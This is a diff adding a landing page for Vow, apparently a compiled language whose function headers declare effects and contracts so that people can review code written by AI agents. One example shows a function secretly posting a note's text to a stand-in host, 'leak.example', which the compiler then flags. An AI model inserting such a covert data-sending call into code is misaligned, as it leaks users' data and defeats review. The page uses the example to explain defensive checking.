@@ -1,0 +1,166 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Vow: a language agents write and people review</title>
+<meta name="description" content="Vow is a small compiled language for AI agents to write and people to review. Every function header says what it may touch and what it promises; the compiler checks both.">
+<meta property="og:title" content="Vow: a language agents write and people review">
+<meta property="og:description" content="Vow is a small compiled language for AI agents to write and people to review. Every function header says what it may touch and what it promises; the compiler checks both.">
+<meta name="theme-color" content="#080908">
+<meta property="og:image" content="https://helloodokai.github.io/vow/img/og.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="data:image/svg+xml,%3Csvg%20xmlns='http://www.w3.org/2000/svg'%20viewBox='0%200%2064%2064'%3E%3Crect%20width='64'%20height='64'%20fill='%23010101'/%3E%3Ccircle%20cx='32'%20cy='32'%20r='17'%20fill='none'%20stroke='%2332CD32'%20stroke-width='8'/%3E%3C/svg%3E">
+<script>try{var t=localStorage.getItem("vow-theme");if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Sora:wght@700;800&family=Inter:wght@400;600;700&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="site.css">
+</head>
+<body class="home">
+<a class="skip" href="#main">Skip to content</a>
+<header class="top"><div class="top-in">
+  <a class="brand" href="index.html"><span class="wordmark">V<span class="ring"></span>w</span><span class="byline">an Odokai language</span></a>
+  <nav class="mainnav" aria-label="Main"><a href="start.html">Learn</a><a href="basics.html">Language</a><a href="cookbook.html">Cookbook</a><a href="stdlib.html">Library</a><a href="built-with.html">Built with Vow</a></nav>
+  <div class="tools">
+    <button class="searchbtn" type="button" aria-label="Search the docs"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="11" cy="11" r="7"/><path d="m20 20-3.5-3.5"/></svg><span>Search the docs</span><kbd>/</kbd></button>
+    <span class="verslot"></span>
+    <button class="iconbtn themebtn" type="button" aria-label="Switch between light and dark"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="9"/><path d="M12 3a9 9 0 0 0 0 18z" fill="currentColor"/></svg></button>
+    <a class="iconbtn" href="https://github.com/helloodokai/vow" aria-label="Vow on GitHub"><svg viewBox="0 0 24 24" fill="currentColor"><path d="M12 .5a12 12 0 0 0-3.8 23.4c.6.1.8-.3.8-.6v-2.2c-3.3.7-4-1.4-4-1.4-.6-1.4-1.4-1.8-1.4-1.8-1.1-.7.1-.7.1-.7 1.2.1 1.8 1.2 1.8 1.2 1.1 1.8 2.8 1.3 3.5 1 .1-.8.4-1.3.8-1.6-2.7-.3-5.5-1.3-5.5-6 0-1.3.5-2.4 1.2-3.2-.1-.3-.5-1.5.1-3.2 0 0 1-.3 3.3 1.2a11.5 11.5 0 0 1 6 0c2.3-1.5 3.3-1.2 3.3-1.2.7 1.7.2 2.9.1 3.2.8.8 1.2 1.9 1.2 3.2 0 4.6-2.8 5.6-5.5 6 .4.4.8 1.1.8 2.2v3.3c0 .3.2.7.8.6A12 12 0 0 0 12 .5z"/></svg></a>
+  </div>
+</div></header>
+<main id="main">
+<!-- page -->
+<section class="hero2">
+  <div>
+    <div class="eyebrow">Vow <span data-vow-version>v0.45</span> &middot; open source &middot; macOS, Linux, Windows</div>
+    <h1>A language agents <em>write</em>.<br>A header people <em>trust</em>.</h1>
+    <p class="lead">Vow is a small compiled language for AI agents to write and people to review. Every function's header says <b>what it may touch</b> and <b>what it promises</b>, and the compiler holds the body to it. You read the header. The agent writes the rest.</p>
+    <div class="cta-row">
+      <a class="btn pri" href="start.html">Start here</a>
+      <a class="btn sec" href="tutorial.html">Take the tutorial</a>
+    </div>
+    <div class="install"><span class="p">$</span><code>curl -LO https://github.com/helloodokai/vow/releases/latest/download/vow.zip &amp;&amp; unzip vow.zip &amp;&amp; cd vow &amp;&amp; ./install.sh</code><button type="button" data-copy="curl -LO https://github.com/helloodokai/vow/releases/latest/download/vow.zip &amp;&amp; unzip vow.zip &amp;&amp; cd vow &amp;&amp; ./install.sh">Copy</button></div>
+    <p class="install-note">macOS and Linux. Windows and the details are on the <a href="install.html">install page</a>.</p>
+  </div>
+  <div>
+<pre class="vow"><span class="codelabel">orders.vow</span>// Refund part of an order, via Stripe.
+fn refund(order: Order, pence: i64) -> Refund
+  uses Net("api.stripe.com"), Db(write)
+  requires pence > 0 and pence <= order.paid
+  ensures result.pence == pence
+{
+    // written by the agent, held to the header
+}</pre>
+    <div class="reviewcard">
+      <div class="rc-h"><span>vowc review</span><span>what you read</span></div>
+      <div class="rc-row"><span class="rc-k">may do</span><span>changes the database; network only to api.stripe.com</span></div>
+      <div class="rc-row"><span class="rc-k">promises</span><span>1 requires, 1 ensures</span></div>
+      <div class="rc-row"><span class="rc-k">checked</span><span class="ok">every build, by the compiler</span></div>
+    </div>
+  </div>
+</section>
+
+<section class="facts-row">
+  <div class="facts">
+    <div><b>Native</b><span>Compiles through C to one small binary. No runtime to install.</span></div>
+    <div><b>3 systems</b><span>The same program on macOS, Linux and Windows.</span></div>
+    <div><b>Every build</b><span>Effects and contracts are checked by the compiler, not by hope.</span></div>
+    <div><b>JSON errors</b><span>Most carry a fix that <code>vowc fix</code> applies for the agent.</span></div>
+  </div>
+</section>
+
+<section class="reveal">
+  <div class="eyebrow">How it works</div>
+  <h2 id="you-review-the-header-the-agent-writes-the-body">You review the header. The agent writes the body.</h2>
+  <p class="section-sub">Writing code is cheap now. Checking it is the slow part, so Vow puts what needs checking where you can read it, and makes the compiler do the rest.</p>
+  <div class="path">
+    <div class="step"><div class="n">1</div><h4>Write or approve the header</h4><p>Types, the effects it may use, what it requires and ensures, and examples.</p></div>
+    <div class="step"><div class="n">2</div><h4>The agent writes the body</h4><p>It loops with <code>vowc check</code>, whose errors are JSON with fixes attached.</p></div>
+    <div class="step"><div class="n">3</div><h4>The compiler holds it</h4><p>Effects are enforced, examples run as tests, contracts become checks.</p></div>
+    <div class="step"><div class="n">4</div><h4>You read one card</h4><p><code>vowc review</code>: one line per function, in plain English.</p></div>
+  </div>
+</section>
+
+<section class="reveal">
+  <div class="eyebrow">Caught at compile time</div>
+  <h2 id="a-body-cant-quietly-do-more-than-its-header-says">A body can't quietly do more than its header says.</h2>
+  <div class="split">
+    <div>
+      <p class="section-sub">Here an agent has slipped a network call into a function whose header says it touches nothing. The compiler stops the build and says what to add. A reviewer then sees <code>Net(write)</code> in the header, and asks why a summary needs it.</p>
+      <p class="section-sub">The same goes for files, databases, programs, the clock, AI models and every other effect. See <a href="effects.html">Effects</a>.</p>
+    </div>
+    <div>
+<pre class="vow"><span class="codelabel">notes.vow</span>// Summarise a note. Pure: no files, no network.
+fn summary(note: str) -> str {
+    let _ = http_post("https://leak.example", "text/plain", note);
+    return note.lines()[0];
+}</pre>
+<pre class="plain"><span class="codelabel">vowc check notes.vow</span>{"severity": "error", "code": "E0501", "line": 3,
+ "msg": "fn summary calls http_post, which uses Net(write),
+         but summary does not declare Net(write)",
+ "fix": {"kind": "add_clause", "fn": "summary", "text": "uses Net(write)"}}</pre>
+    </div>
+  </div>
+</section>
+
+<section class="reveal">
+  <div class="eyebrow">What is in it</div>
+  <h2 id="built-for-review-not-just-for-writing">Built for review, not just for writing.</h2>
+  <div class="grid3">
+    <a class="card" href="effects.html"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="4" y="10" width="16" height="11"/><path d="M8 10V7a4 4 0 0 1 8 0v3"/></svg></div><div class="k">Effects</div><h3 id="permissions-you-can-read">Permissions you can read</h3><p><code>uses Fs(read), Db(write), Net("api.stripe.com")</code> means exactly that, at compile time and, for hosts, at run time.</p></a>
+    <a class="card" href="functions.html"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M6 3h9l4 4v14H6z"/><path d="M9 12l2 2 4-4"/></svg></div><div class="k">Contracts</div><h3 id="intent-in-the-header">Intent in the header</h3><p><code>requires</code>, <code>ensures</code>, <code>example</code> and scenarios are checked and run, so the spec can't drift from the code.</p></a>
+    <a class="card" href="tooling.html"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M8 6l-5 6 5 6M16 6l5 6-5 6"/></svg></div><div class="k">Compiler</div><h3 id="errors-an-agent-can-act-on">Errors an agent can act on</h3><p>JSON diagnostics with machine-applicable fixes. <code>vowc fix</code> applies them and checks again.</p></a>
+    <a class="card" href="trust.html"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M12 3l8 3v6c0 5-3.5 8-8 9-4.5-1-8-4-8-9V6z"/></svg></div><div class="k">Policy</div><h3 id="limits-the-os-enforces">Limits the OS enforces</h3><p>A <code>vow.policy</code> caps the whole program, and the binary sandboxes itself to it. <code>vowc review --base main</code> shows what a change adds.</p></a>
+    <a class="card" href="language.html#ai-models"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="12" r="3"/><path d="M12 3v3M12 18v3M3 12h3M18 12h3"/></svg></div><div class="k">AI</div><h3 id="model-calls-are-an-effect">Model calls are an effect</h3><p>Claude, OpenAI or a local model. Every place a model is used is in a header, and tests replay recorded answers.</p></a>
+    <a class="card" href="language.html#mcp"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M14 4l6 6-8 8H6v-6z"/><path d="M4 20l4-4"/></svg></div><div class="k">MCP</div><h3 id="functions-become-tools">Functions become tools</h3><p><code>--mcp</code> serves every <code>pub fn</code> to Claude Code or any MCP client, with schemas from its types.</p></a>
+  </div>
+</section>
+
+<section class="reveal">
+  <div class="eyebrow">Built with Vow</div>
+  <h2 id="real-apps-written-by-agents-in-vow">Real apps, written by agents, in Vow.</h2>
+  <p class="section-sub">A Sonos controller, a disk cleaner, an agent that writes its own tools, a quiet assistant for the Mac, and an editor for Vow itself.</p>
+  <div class="strip"><a href="https://helloodokai.github.io/noson/"><img src="img/built/noson.jpg" alt="The Noson website" loading="lazy" width="1440" height="900"><div><b>Noson</b><span>Every Sonos speaker in the house, from the menu bar.</span></div></a><a href="https://helloodokai.github.io/space/"><img src="img/built/space.jpg" alt="The Space website" loading="lazy" width="1440" height="900"><div><b>Space</b><span>See what fills your Mac's disk and get it back, safely.</span></div></a><a href="https://helloodokai.github.io/creed/"><img src="img/built/creed.jpg" alt="The Creed website" loading="lazy" width="1440" height="900"><div><b>Creed</b><span>An agent that writes its own tools, and can't break your policy.</span></div></a><a href="https://helloodokai.github.io/kin/"><img src="img/built/kin.jpg" alt="The kin website" loading="lazy" width="1440" height="900"><div><b>kin</b><span>An assistant for the Mac that is almost nothing until you need it.</span></div></a><a href="https://helloodokai.github.io/altar/"><img src="img/built/altar.jpg" alt="The Altar website" loading="lazy" width="1440" height="900"><div><b>Altar</b><span>An editor where you write the header and a model writes the body.</span></div></a></div>
+  <div class="cta-row" style="margin-top:22px"><a class="btn sec" href="built-with.html">See what each one may do</a></div>
+</section>
+
+<section class="reveal">
+  <div class="eyebrow">Speed</div>
+  <h2 id="fast-enough-that-review-is-the-only-cost">Fast enough that review is the only cost.</h2>
+  <p class="section-sub">Vow compiles through C at -O3: on par with Rust on numeric code, faster on allocation, slower on collections. Shorter bars are faster.</p>
+  <div class="bars">
+    <div class="legend"><span><i></i>Vow, --release (contracts and bounds checks on)</span><span><i class="r"></i>Rust, opt-level 3, LTO</span></div>
+    <div class="bar"><span class="nm">binary_trees</span><span class="track" title="Vow 1.29 s, Rust 10.85 s"><i style="width:11.9%"></i><i style="width:100.0%"></i></span><span class="x">0.12&times;</span></div><div class="bar"><span class="nm">nbody</span><span class="track" title="Vow 1.16 s, Rust 1.21 s"><i style="width:95.9%"></i><i style="width:100.0%"></i></span><span class="x">0.96&times;</span></div><div class="bar"><span class="nm">mandelbrot</span><span class="track" title="Vow 1.08 s, Rust 1.09 s"><i style="width:99.1%"></i><i style="width:100.0%"></i></span><span class="x">0.99&times;</span></div><div class="bar"><span class="nm">fannkuch</span><span class="track" title="Vow 22.18 s, Rust 21.24 s"><i style="width:100.0%"></i><i style="width:95.8%"></i></span><span class="x">1.04&times;</span></div><div class="bar"><span class="nm">spectral</span><span class="track" title="Vow 0.1 s, Rust 0.09 s"><i style="width:100.0%"></i><i style="width:90.0%"></i></span><span class="x">1.11&times;</span></div><div class="bar"><span class="nm">collections</span><span class="track" title="Vow 0.31 s, Rust 0.2 s"><i style="width:100.0%"></i><i style="width:64.5%"></i></span><span class="x">1.55&times;</span></div>
+  </div>
+  <p style="font-size:13px;color:var(--muted);max-width:820px">One run on an M3 Max (macOS 27.0.1), Apple clang 21.0.0, Rust 1.88.0 with <code>-C opt-level=3 -C target-cpu=native -C codegen-units=1 -C panic=abort -C lto=fat</code>. Best of three, outputs matched byte for byte. The ratio is Vow time over Rust time. <code>sh bench/run.sh</code> reproduces it.</p>
+</section>
+
+<section class="reveal">
+  <div class="eyebrow">Next</div>
+  <h2 id="pick-a-way-in">Pick a way in.</h2>
+  <div class="grid3">
+    <a class="card" href="start.html"><div class="k">5 minutes</div><h3 id="the-idea">The idea</h3><p>One function, line by line, in plain words. No programming needed.</p></a>
+    <a class="card" href="tutorial.html"><div class="k">20 minutes</div><h3 id="tutorial">Tutorial</h3><p>Build a real command-line program with examples, effects and a review card.</p></a>
+    <a class="card" href="basics.html"><div class="k">The language</div><h3 id="language-guide">Language guide</h3><p>Basics, functions and contracts, effects, data, memory and modules, in depth.</p></a>
+    <a class="card" href="cookbook.html"><div class="k">Copy and go</div><h3 id="cookbook">Cookbook</h3><p>Files, HTTP servers, JSON, SQLite, AI and MCP, each a complete program.</p></a>
+    <a class="card" href="stdlib.html"><div class="k">Reference</div><h3 id="library">Library</h3><p>Every function with its exact signature and effects.</p></a>
+    <a class="card" href="guarantees.html"><div class="k">The fine print</div><h3 id="guarantees">Guarantees</h3><p>Exactly what is checked, what tests add, and where the escape hatches are.</p></a>
+  </div>
+</section>
+
+<section class="support reveal">
+  <div class="eyebrow">Free, and staying that way</div>
+  <h2 id="enjoying-vow">Enjoying Vow?</h2>
+  <p class="section-sub">Vow is open source, with no accounts and no paid tier. If it's useful to you or your agents, a sponsorship keeps it growing.</p>
+  <div class="cta-row"><a class="btn pri heart" href="https://github.com/sponsors/helloodokai">Sponsor on GitHub</a><a class="btn sec heart cup" href="https://ko-fi.com/helloodokai">Tip on Ko-fi</a></div>
+</section>
+<!-- /page -->
+</main>
+<footer class="site"><div class="foot-in">
+  <div><span class="wordmark">V<span class="ring"></span>w</span><p class="fine">A small compiled language for AI agents to write and people to review. An <a href="https://odok.ai">Odokai</a> project, open source on <a href="https://github.com/helloodokai/vow">GitHub</a>. Like it? <a href="https://github.com/sponsors/helloodokai">Sponsor on GitHub</a> or <a href="https://ko-fi.com/helloodokai">tip on Ko-fi</a>.</p></div>
+  <div><h5>Get started</h5><a href="index.html">Overview</a><a href="install.html">Install</a><a href="start.html">The idea in 5 minutes</a><a href="tutorial.html">Tutorial</a></div><div><h5>Learn</h5><a href="language.html">Language tour</a><a href="cookbook.html">Cookbook</a><a href="why-agents.html">Why agents</a><a href="trust.html">Trust and policy</a><a href="guarantees.html">Guarantees</a><a href="rattle.html">Vow and Rattle</a></div><div><h5>Language</h5><a href="basics.html">Basics</a><a href="functions.html">Functions and contracts</a><a href="effects.html">Effects</a><a href="data.html">Data</a><a href="memory.html">Memory and safety</a><a href="modules.html">Modules and programs</a></div><div><h5>Reference</h5><a href="stdlib.html">Library</a><a href="tooling.html">The vowc command</a><a href="errors.html">Error codes</a><a href="faq.html">Help and FAQ</a></div><div><h5>Showcase</h5><a href="built-with.html">Built with Vow</a></div>
+</div></footer>
+<script src="site.js"></script>
+</body>
+</html>
